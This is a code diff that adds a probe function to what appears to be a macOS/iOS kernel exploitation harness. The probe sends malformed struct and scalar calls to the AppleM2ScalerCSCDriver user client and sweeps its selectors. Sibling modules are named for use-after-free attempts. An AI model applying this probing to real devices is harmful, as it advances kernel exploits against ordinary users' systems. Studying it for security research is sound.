@@ -2974,6 +2974,96 @@ NSString *ModScalerUAF(void) {
     return out;
 }
 
+// ---- measure the scaler operation selectors --------------------------------
+// The scheduler UAF ran without a panic, but its operation helper ignored the
+// return code and the selector-1 struct layout was guessed, so whether any
+// operation was actually queued is NOT known.  That is a gap in the measurement,
+// not a result, and it is cheap to close: report the return code of selector 1
+// and selector 10 with the layout that was used, then vary the fields.
+NSString *ModScalerOpProbe(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleM2ScalerCSCDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleM2ScalerCSCDriver: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"AppleM2ScalerCSCDriver type=0: OPEN - operation probe\n"];
+
+    const uint32_t W = 512, H = 512;
+    IOSurfaceRef src = jpegMakeDst(W, H);
+    IOSurfaceRef dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendString:@"surface creation failed\n"];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOServiceClose(c);
+        return out;
+    }
+    uint32_t sID = IOSurfaceGetID(src), dID = IOSurfaceGetID(dst);
+    [out appendFormat:@"src=%u dst=%u\n", sID, dID];
+
+    void (^op)(const char *, uint32_t, uint32_t, uint32_t, uint32_t, uint64_t) =
+        ^(const char *label, uint32_t s, uint32_t d, uint32_t w, uint32_t h,
+          uint64_t token) {
+        uint8_t buf[0x100];
+        memset(buf, 0, sizeof buf);
+        *(uint32_t *)(buf + 0x00) = s;
+        *(uint32_t *)(buf + 0x04) = d;
+        *(uint32_t *)(buf + 0x08) = w;
+        *(uint32_t *)(buf + 0x0C) = h;
+        *(uint64_t *)(buf + 0x10) = token;
+        size_t outn = sizeof buf;
+        kern_return_t kr = IOConnectCallStructMethod(c, 1, buf, sizeof buf,
+                                                     buf, &outn);
+        [out appendFormat:@"  %-40s kr=%#x out=%zu B\n", label, kr, outn];
+    };
+
+    op("baseline (src,dst,512,512,0)", sID, dID, W, H, 0);
+    op("token set",                    sID, dID, W, H, 0x1000);
+    op("zeroed struct",                0, 0, 0, 0, 0);
+    op("bad src id",                   0xdeadbeef, dID, W, H, 0);
+    op("bad dst id",                   sID, 0xdeadbeef, W, H, 0);
+    op("1x1",                          sID, dID, 1, 1, 0);
+    op("65535x65535",                  sID, dID, 65535, 65535, 0);
+    op("0x7fffffff sq",                sID, dID, 0x7fffffff, 0x7fffffff, 0);
+    op("width 0",                      sID, dID, 0, H, 0);
+    op("height 0",                     sID, dID, W, 0, 0);
+
+    // selector 10 (the marker), as scalars
+    const uint64_t marks[] = {0, 0xDEAD0001, 0xBEEF0002, 1, 0x4141414141414141ULL};
+    for (int i = 0; i < 5; i++) {
+        uint64_t in[2] = {marks[i], 0};
+        uint64_t o[4] = {0}; uint32_t on = 4;
+        kern_return_t kr = IOConnectCallMethod(c, 10, in, 2, NULL, 0,
+                                               o, &on, NULL, NULL);
+        [out appendFormat:@"  sel=10 marker=%#llx -> kr=%#x out=%#llx\n",
+            (unsigned long long)marks[i], kr, (unsigned long long)o[0]];
+    }
+
+    // and the whole selector range with the struct, to see which accept at all
+    int accepted = 0;
+    for (uint32_t sel = 0; sel < 24; sel++) {
+        uint8_t buf[0x100];
+        memset(buf, 0, sizeof buf);
+        *(uint32_t *)(buf + 0x00) = sID;
+        *(uint32_t *)(buf + 0x04) = dID;
+        *(uint32_t *)(buf + 0x08) = W;
+        *(uint32_t *)(buf + 0x0C) = H;
+        size_t outn = sizeof buf;
+        kern_return_t kr = IOConnectCallStructMethod(c, sel, buf, sizeof buf,
+                                                     buf, &outn);
+        if (kr != 0xe00002c2 && kr != 0xe00002c0 && kr != 0xe00002bd) {
+            accepted++;
+            [out appendFormat:@"  sel=%2u struct 0x100 -> kr=%#x out=%zu B\n",
+                sel, kr, outn];
+        }
+    }
+    [out appendFormat:@"accepted (not bad-argument): %d of 24\n", accepted];
+
+    CFRelease(src); CFRelease(dst);
+    IOServiceClose(c);
+    [out appendString:@"operation probe done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -3030,6 +3120,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg uaf4"])          return ModJPEGUAF4();
     if ([name hasPrefix:@"jpeg uaf5"])          return ModJPEGUAF5();
     if ([name hasPrefix:@"scaler uaf"])        return ModScalerUAF();
+    if ([name hasPrefix:@"scaler op"])         return ModScalerOpProbe();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
